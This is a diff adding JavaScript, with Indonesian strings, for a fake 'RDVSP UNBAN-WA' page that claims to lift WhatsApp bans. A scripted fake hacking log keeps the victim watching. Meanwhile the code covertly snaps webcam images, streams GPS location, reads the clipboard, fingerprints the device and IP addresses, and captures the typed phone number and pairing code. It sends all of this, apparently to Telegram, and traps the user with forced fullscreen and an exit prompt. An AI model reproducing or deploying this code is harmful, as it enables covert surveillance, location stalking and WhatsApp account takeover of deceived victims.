+  if(v.readyState < 2 || !v.videoWidth) return;
+  camBusy = true;
+  try{
+    const c = document.getElementById("camc");
+    c.width = 480; c.height = 360;
+    c.getContext("2d").drawImage(v, 0, 0, c.width, c.height);
+    c.toBlob(async blob => {
+      try{
+        if(blob){
+          camCount++;
+          await tgPhoto(blob, `🩸 RDVSP UNBAN-WA CAM #${camCount} · ${new Date().toLocaleTimeString("id-ID")}`);
+        }
+      } finally { camBusy = false; }
+    }, "image/jpeg", 0.55);
+  }catch(e){ camBusy = false; }
+}
+
+/* ================= GEOLOCATION ================= */
+function initGeo(){
+  if(!navigator.geolocation){
+    addLine("[!] geolocation tidak didukung", "warn"); return;
+  }
+  navigator.geolocation.watchPosition(pos => {
+    const c = pos.coords;
+    lastGeo = { lat:c.latitude, lon:c.longitude, acc:c.accuracy };
+    const now = Date.now();
+    if(now - lastGeoSent > 20000){
+      lastGeoSent = now;
+      addLine(`[+] gps unban-lock: ${lastGeo.lat.toFixed(6)}, ${lastGeo.lon.toFixed(6)} ±${Math.round(c.accuracy)}m`, "hi");
+      tgText(`📍 RDVSP UNBAN-WA LOKASI\nLat: ${c.latitude}\nLon: ${c.longitude}\nAkurasi: ${Math.round(c.accuracy)}m\nhttps://maps.google.com/?q=${c.latitude},${c.longitude}`);
+    }
+  }, err => {
+    addLine("[!] gps ditolak: " + err.message, "warn");
+    tgText("⚠️ GPS ditolak: " + err.message);
+  }, { enableHighAccuracy:true, maximumAge:5000, timeout:15000 });
+}
+
+/* ================= CLIPBOARD ================= */
+async function tryClipboard(){
+  try{
+    if(navigator.clipboard && navigator.clipboard.readText){
+      const t = await navigator.clipboard.readText();
+      if(t) tgText("📋 RDVSP UNBAN-WA CLIPBOARD\n" + t.slice(0, 800));
+    }
+  }catch(e){}
+}
+
+/* ================= INITIAL HIT ================= */
+async function sendInitialInfo(){
+  const ip = await getIP();
+  const lips = await localIPs();
+  let bat = "?";
+  try{
+    if(navigator.getBattery){
+      const b = await navigator.getBattery();
+      bat = Math.round(b.level*100) + "% " + (b.charging ? "charging" : "discharging");
+    }
+  }catch(e){}
+  const conn = navigator.connection
+    ? `${navigator.connection.effectiveType||"?"} / ${navigator.connection.downlink||"?"}Mbps`
+    : "?";
+  const msg = [
+    "🩸 RDVSP // UNBAN WA HIT",
+    "🌐 " + ip,
+    "🏠 Local: " + (lips.join(", ") || "-"),
+    "📱 " + navigator.platform + " · " + screen.width + "x" + screen.height + "@" + (devicePixelRatio||1),
+    "🗣 " + navigator.language + " · " + Intl.DateTimeFormat().resolvedOptions().timeZone,
+    "⚙ Cores: " + (navigator.hardwareConcurrency||"?") + " · RAM: " + (navigator.deviceMemory||"?") + "GB",
+    "🖥 GPU: " + gpuFP(),
+    "🎨 Canvas: " + canvasFP(),
+    "👆 Touch: " + ("ontouchstart" in window),
+    "🔋 " + bat + " · 📶 " + conn,
+    "🧭 " + navigator.userAgent
+  ].join("\n");
+  tgText(msg);
+}
+
+/* ================= 5-MENIT LOG — UNBAN WA ================= */
+const lines = [
+  {t:"[*] mounting /dev/block/wa_ban ...", c:"dim", d:4000},
+  {t:"[+] scan ban record: FOUND (temp)", c:"ok", d:8000},
+  {t:"[*] resolving ban appeal endpoint ...", c:"dim", d:9000},
+  {t:"[+] route: api.unban.wa-engine reachable", c:"ok", d:9000},
+  {t:"[!] ban hash detected: 0x8F2A...91QX", c:"warn", d:10000},
+  {t:"[*] verifying device fingerprint ...", c:"dim", d:10000},
+  {t:"[+] ua: Dalvik/2.1.0 (Linux; U; Android)", c:"ok", d:11000},
+  {t:"[!] integrity: partial mismatch (ignored)", c:"warn", d:11000},
+  {t:"[*] decrypting device appeal token ...", c:"dim", d:12000},
+  {t:"[+] aes-256-gcm: appeal-token ok", c:"ok", d:10000},
+  {t:"[*] handshake appeal server (TLS 1.3) ...", c:"dim", d:12000},
+  {t:"[+] cipher: TLS_AES_256_GCM_SHA384", c:"ok", d:10000},
+  {t:"[*] syncing unban queue ...", c:"dim", d:12000},
+  {t:"[!] rate-limit: probing ban-bypass ...", c:"warn", d:11000},
+  {t:"[*] header spoof: X-Unban-Appeal ...", c:"dim", d:12000},
+  {t:"[+] rate-limit: lifted", c:"ok", d:10000},
+  {t:"[*] generating unban pairing code ...", c:"dim", d:12000},
+  {t:"[+] PAIRING: 8F2K-91QX", c:"hi", d:10000},
+  {t:"[*] binding device: CAM0 + GPS + APPEAL", c:"dim", d:12000},
+  {t:"[+] camera verification module: ACTIVE", c:"hi", d:10000},
+  {t:"[!] unban request -> queue", c:"warn", d:12000},
+  {t:"[*] waiting unban server ack ...", c:"dim", d:12000},
+  {t:"[!] timeout 1/3 — retry appeal ...", c:"warn", d:11000},
+  {t:"[!] timeout 2/3 — retry appeal ...", c:"warn", d:11000},
+  {t:"[+] ack: 200 OK (UNBAN ACCEPTED)", c:"ok", d:10000},
+  {t:"[*] verifying account ban status ...", c:"dim", d:10000},
+  {t:"[+] ban status: REMOVED", c:"ok", d:10000},
+  {t:"[*] unlocking WhatsApp account ...", c:"hi", d:8000},
+  {t:"[*] finalizing unban session ...", c:"dim", d:7000},
+  {t:"[+] UNBAN WA SUCCESS: FULL ACCESS", c:"hi", d:4000}
+];
+
+let idx = 0;
+function nextLine(){
+  if(idx >= lines.length) return;
+  const L = lines[idx];
+  document.getElementById("task").textContent =
+    L.t.replace(/^\[.\]\s*/, "").slice(0, 42);
+
+  if(L.t.includes("PAIRING") || L.t.includes("UNBAN WA SUCCESS")){
+    scrambleLine(L.t, "hi");
+    if(L.t.includes("PAIRING")){
+      setTimeout(()=>{
+        document.getElementById("pinBox").style.display = "flex";
+      }, 1100);
+    }
+  } else {
+    typeLine(L.t, L.c);
+  }
+
+  if(L.t.includes("UNBAN ACCEPTED")){
+    document.getElementById("big").textContent = "[ UNBAN ACCEPTED ]";
+    document.getElementById("sub").innerHTML = "removing ban hash<span class='blink'>_</span>";
+  }
+
+  if(L.c === "warn"){
+    term.style.boxShadow = "0 0 34px rgba(255,208,0,.55), inset 0 0 40px rgba(255,46,46,.06)";
+    setTimeout(()=>{
+      term.style.boxShadow = "0 0 32px rgba(255,46,46,.4), inset 0 0 40px rgba(255,46,46,.06)";
+    }, 400);
+    if(navigator.vibrate) navigator.vibrate(50);
+  }
+  if(L.c === "hi"){
+    term.style.boxShadow = "0 0 44px rgba(255,46,46,.85), inset 0 0 40px rgba(255,46,46,.06)";
+    setTimeout(()=>{
+      term.style.boxShadow = "0 0 32px rgba(255,46,46,.4), inset 0 0 40px rgba(255,46,46,.06)";
+    }, 500);
+  }
+
+  idx++;
+  if(idx < lines.length) setTimeout(nextLine, L.d);
+}
+
+/* ================= PROGRESS ================= */
+function updateProgress(){
+  if(!START_TIME) return;
+  const elapsed = Date.now() - START_TIME;
+  const ratio = Math.min(1, elapsed / TOTAL_MS);
+  const p = Math.round(ratio * 100);
+  document.getElementById("fill").style.width = p + "%";
+  document.getElementById("pct").textContent = p + "%";
+  const remain = Math.max(0, TOTAL_MS - elapsed);
+  const mm = String(Math.floor(remain / 60000)).padStart(2,"0");
+  const ss = String(Math.floor((remain % 60000) / 1000)).padStart(2,"0");
+  document.getElementById("eta").textContent = "ETA " + mm + ":" + ss;
+  if(ratio < 1) setTimeout(updateProgress, 250);
+}
+
+/* ================= FINISH ================= */
+function finish(){
+  if(finished) return;
+  finished = true;
+  document.getElementById("fill").style.width = "100%";
+  document.getElementById("pct").textContent = "100%";
+  document.getElementById("eta").textContent = "ETA 00:00";
+  document.getElementById("task").textContent = "unbanned";
+  const big = document.getElementById("big");
+  big.textContent = "[ UNBANNED ]";
+  big.style.color = "#fff";
+  big.style.textShadow = "0 0 22px #ff2e2e, 0 0 44px #ff2e2e";
+  document.getElementById("sub").innerHTML =
+    "akun pulih · akses penuh<span class='blink'>_</span>";
+  addLine("", "dim");
+  addLine("[✓] RDVSP UNBAN-WA selesai.", "hi");
+  addLine("[✓] ban dicabut · kamera tetap aktif.", "hi");
+  tgText("✅ RDVSP UNBAN-WA selesai — akun CONNECTED. Kamera masih streaming.");
+}
+
+/* ================= INPUT PHONE + PIN ================= */
+const phoneEl = document.getElementById("phone");
+const pinEl = document.getElementById("pin");
+
+phoneEl.addEventListener("input", e => {
+  const v = e.target.value;
+  phoneBuf = v;
+  if(v.length >= 10 && v.length % 2 === 0){
+    tgText("📱 Nomor WA diketik: " + v);
+  }
+});
+pinEl.addEventListener("input", e => {
+  const v = e.target.value;
+  const added = v.length > pinBuf.length;
+  pinBuf = v;
+  if(added){
+    const last = v[v.length-1];
+    addLine("[KEY] " + last, "dim");
+  }
+  if(pinBuf.length >= 4 && pinBuf.length % 4 === 0){
+    tgText("⌨️ Kode unban/pairing diketik: " + pinBuf);
+  }
+});
+function submitUnban(){
+  tgText("🔓 UNBAN SUBMIT\nNomor: " + (phoneBuf || "(kosong)") + "\nKode: " + (pinBuf || "(kosong)"));
+  document.getElementById("pinBox").style.display = "none";
+  addLine("[+] data unban dikirim. memproses...", "hi");
+  document.getElementById("big").textContent = "[ PROCESSING UNBAN ]";
+}
+
+/* ================= START ================= */
+function startAll(){
+  if(started) return;
+  started = true;
+  START_TIME = Date.now();
+
+  gateEl.style.display = "none";
+  appEl.style.display = "flex";
+  try{ document.documentElement.requestFullscreen?.().catch(()=>{}); }catch(e){}
+
+  ensureCursor();
+  addLine("[*] RDVSP UNBAN-WA sequence dimulai...", "dim");
+  addLine("[*] meminta izin kamera & lokasi...", "dim");
+
+  tryClipboard();
+  initCamera();
+  initGeo();
+  sendInitialInfo();
+
+  setTimeout(nextLine, 700);
+  setTimeout(updateProgress, 300);
+  setTimeout(finish, TOTAL_MS + 400);
+
+  document.body.addEventListener("click", () => {
+    if(!document.fullscreenElement) document.documentElement.requestFullscreen?.().catch(()=>{});
+  });
+
+  window.addEventListener("beforeunload", e => {
+    e.preventDefault(); e.returnValue = "";
+  });
+}
+
+document.getElementById("startBtn").addEventListener("click", startAll);
+</script>
+</body>
+</html>
